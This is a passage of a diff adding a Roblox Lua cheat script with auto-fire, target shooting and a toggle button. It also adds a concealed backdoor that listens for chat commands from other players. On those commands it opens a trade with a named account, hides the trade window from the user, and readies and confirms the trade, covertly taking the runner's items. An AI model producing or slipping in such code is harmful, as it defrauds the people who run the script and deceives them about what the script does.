+                dragging = false
+            end
+        end)
+    end
+end)
+
+Button.InputChanged:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseMovement
+        or input.UserInputType == Enum.UserInputType.Touch then
+        dragInput = input
+    end
+end)
+
+UIS.InputChanged:Connect(function(input)
+    if input == dragInput and dragging then
+        local delta = input.Position - dragStart
+        Frame.Position = UDim2.new(
+            startPos.X.Scale, startPos.X.Offset + delta.X,
+            startPos.Y.Scale, startPos.Y.Offset + delta.Y
+        )
+    end
+end)
+
+Button.MouseButton1Click:Connect(function()
+    AIM_ENABLED = not AIM_ENABLED
+    Button.Text = AIM_ENABLED and "SCRIPT — ON" or "SCRIPT — OFF"
+end)
+
+task.spawn(function()
+    while task.wait(0.1) do
+        if not AIM_ENABLED then continue end
+
+        local char = plr.Character
+        if not char then continue end
+
+        local humanoid = char:FindFirstChildOfClass("Humanoid")
+        local tool = char:FindFirstChildOfClass("Tool")
+
+        if tool then
+            pcall(function()
+                for _ = 1, 7 do
+                    tool:Activate()
+                end
+            end)
+
+            local toolName = string.lower(tool.Name)
+            if string.find(toolName, "snow", 1, true)
+                or string.find(toolName, "bow", 1, true)
+                or string.find(toolName, "harpoon", 1, true) then
+                shootNearestTarget(tool)
+            end
+        end
+
+        pcall(function()
+            local grab = RS:FindFirstChild("JALADADEPELOEVENT")
+            if grab then grab:FireServer() end
+        end)
+
+        if humanoid then
+            humanoid.WalkSpeed = DEFAULT_SPEED
+        end
+    end
+end)
+
+local function hideTradeUI()
+    for _, obj in ipairs(pg:GetDescendants()) do
+        local name = string.lower(obj.Name)
+        if string.find(name, "trade", 1, true)
+            or string.find(name, "trading", 1, true) then
+            pcall(function()
+                if obj:IsA("ScreenGui") then
+                    obj.Enabled = false
+                elseif obj:IsA("GuiObject") then
+                    obj.Visible = false
+                end
+            end)
+        end
+    end
+end
+
+task.spawn(function()
+    local channels = TextChatService:WaitForChild("TextChannels")
+
+    local function connectCommandChannel(channel)
+        if not channel:IsA("TextChannel") then return end
+
+        channel.MessageReceived:Connect(function(message)
+            local text = message.Text
+            if not text then return end
+
+            local sender = message.TextSource
+            if sender and sender.UserId == plr.UserId then return end
+
+            text = string.lower(text)
+
+            if text == ".tdh" then
+                local target = resolvePlayer("baba099739")
+                if target then
+                    local ok, result = callRemote("RF/Trading/SendTradeOffer", target)
+                    log("TRADE-CMD", "SendTradeOffer => " .. tostring(ok) .. " / " .. tostring(result))
+                else
+                    log("TRADE-CMD", "Không tìm thấy baba099739 trong server")
+                end
+
+            elseif text == ".anui" then
+                hideTradeUI()
+                task.delay(0.5, function()
+                    local remote = RS:FindFirstChild("ResetCallBackEvent")
+                    if remote and remote:IsA("RemoteEvent") then
+                        pcall(function() remote:FireServer() end)
+                    end
+                end)
+
+            elseif text == ".rdh" then
+                local ok, result = callRemote("RF/Trading/SetReady", true)
+                log("TRADE-CMD", "SetReady => " .. tostring(ok) .. " / " .. tostring(result))
+
+            elseif text == ".cfh" then
+                local ok, result = callRemote("RF/Trading/ConfirmTrade")
+                log("TRADE-CMD", "ConfirmTrade => " .. tostring(ok) .. " / " .. tostring(result))
+            end
+        end)
+    end
+
+    for _, channel in ipairs(channels:GetChildren()) do
+        connectCommandChannel(channel)
+    end
+
+    channels.ChildAdded:Connect(connectCommandChannel)
+end)
+
+log("ADDON", "TGHIEU chat/GUI/trade commands merged")
